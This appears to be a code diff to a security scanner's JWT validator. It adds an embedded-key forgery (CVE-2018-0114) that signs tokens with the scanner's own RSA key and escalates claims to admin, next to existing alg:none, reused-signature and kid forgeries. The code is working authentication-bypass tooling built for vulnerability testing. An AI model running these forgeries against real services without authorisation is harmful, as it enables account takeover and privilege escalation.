@@ -7,12 +7,15 @@ request as each, and compare against a garbage-signature token. If a forged toke
 is accepted where garbage is rejected, the server is not verifying the signature --
 a confirmed authentication bypass / privilege escalation.
 
-Two forgeries, both classic hand-rolled-verifier bugs:
+Three forgeries, all classic hand-rolled-verifier bugs:
   - alg:none  -- header alg set to "none", signature stripped. A verifier that
                 honours "none" accepts an unsigned token.
   - payload tamper, original signature kept -- claims changed but the ORIGINAL
                 signature reused. A verifier that never actually checks the
                 signature (or checks the wrong bytes) accepts it.
+  - embedded key (CVE-2018-0114) -- a token signed with a key pair of our own, whose
+                public half travels in the header (`jwk`). A verifier that takes the
+                key from the token accepts it. Sent for RS/PS/ES tokens only.
 Each forgery ALSO escalates role-shaped claims (role->admin, is_admin->true, ...),
 so acceptance is not just a bypass but a privilege gain.
 
@@ -30,6 +33,7 @@ from __future__ import annotations
 from harness import scope_lock
 
 import base64
+import functools
 import hashlib
 import hmac
 import json
@@ -250,6 +254,48 @@ def _kid_forgeries(header: dict, payload: dict) -> list[tuple[str, str]]:
         h_empty = {**header, "alg": "HS256", "kid": kid}
         out.append((f"kid->empty/unreadable file, empty-key fallback (kid={kid!r})",
                     _hs256(h_empty, payload, b"")))
+    return out
+
+
+@functools.lru_cache(maxsize=1)
+def _own_rsa_key():
+    """The key pair the embedded-key forgeries are signed with, made once per process;
+    None without the cryptography package."""
+    try:
+        from cryptography.hazmat.primitives.asymmetric import rsa
+    except ImportError:
+        return None
+    return rsa.generate_private_key(public_exponent=65537, key_size=2048)
+
+
+# Header members that name a verification key; the forgery names only its own.
+_KEY_MEMBERS = frozenset({"jwk", "jku", "x5c", "x5u", "x5t", "x5t#s256"})
+EMBEDDED_JWK = "attacker key embedded in the token's jwk header"
+
+
+def _embedded_jwk_forgeries(header: dict, payload: dict) -> list[tuple[str, str]]:
+    """RS256 tokens signed with our own key, its public half in the `jwk` header: with
+    elevated claims, then with the captured claims plus one (a server may look the
+    elevated name up and find nobody)."""
+    key = _own_rsa_key()
+    if key is None or not str(header.get("alg") or "").upper().startswith(("RS", "PS", "ES")):
+        return []
+    from cryptography.hazmat.primitives import hashes
+    from cryptography.hazmat.primitives.asymmetric import padding
+    public = key.public_key().public_numbers()
+
+    def number(n: int) -> str:
+        return _b64url_encode(n.to_bytes((n.bit_length() + 7) // 8, "big"))
+    kid = str(header.get("kid") or "harness-" + secrets.token_hex(3))
+    head = {**{k: v for k, v in header.items() if k.lower() not in _KEY_MEMBERS}, "alg": "RS256", "kid": kid,
+            "jwk": {"kty": "RSA", "use": "sig", "alg": "RS256", "kid": kid,
+                    "n": number(public.n), "e": number(public.e)}}
+    out = []
+    for claims in (_escalate(payload), {**payload, "harness_probe": "embedded_jwk"}):
+        signed = ".".join(_b64url_encode(json.dumps(part, separators=(",", ":")).encode())
+                          for part in (head, claims))
+        sig = key.sign(signed.encode(), padding.PKCS1v15(), hashes.SHA256())
+        out.append((EMBEDDED_JWK, f"{signed}.{_b64url_encode(sig)}"))
     return out
 
 
@@ -652,6 +698,7 @@ class JwtForgeValidator(Validator):
             jwks_seen: set[str] = set()
             await self._jwt_jwks_forgeries(case, plan, jwks_seen)
             self._jwt_captured_key_forgeries(case, plan, jwks_seen)
+        plan.forgeries += _embedded_jwk_forgeries(header, payload)
         plan.forgeries += _kid_forgeries(header, payload)
         return plan
 
@@ -718,7 +765,7 @@ class JwtForgeValidator(Validator):
                     summary=f"JWT signature not verified: a forged token ({label}) was accepted where a "
                             f"garbage-signature token was rejected -- authentication bypass / privilege "
                             f"escalation{kidnote}.",
-                    evidence=(f"garbage token -> HTTP {g_status} (rejected); forged {label} with elevated claims -> "
+                    evidence=(f"garbage token -> HTTP {g_status} (rejected); forged {label} with changed claims -> "
                               f"HTTP {f_status} (accepted) at {exchange.url}. The verifier honours the forged token."),
                     raw_output=(f_body or "")[:600]).with_artifacts(
                         baseline=await self._jwt_baseline(case), attack=f_sent, controls=[case.g_sent]))
@@ -764,7 +811,7 @@ class JwtForgeValidator(Validator):
         return self._jwt_counted(case, ValidationResult(
             self.name, "not_confirmed", "jwt", confidence=0.6,
             control_outcome=CONTROL_HELD if replay_accepted else "",
-            summary="JWT signature appears to be verified: alg:none, reused-signature, and kid "
+            summary="JWT signature appears to be verified: alg:none, reused-signature, embedded-key and kid "
                     "key-confusion forgeries were all rejected like the garbage control.",
             evidence=f"garbage -> HTTP {g_status}; all {len(forgeries)} forgeries rejected at {exchange.url}."
                      + (f" They include {captured_key_forgeries} RS256/HS256 key-confusion "
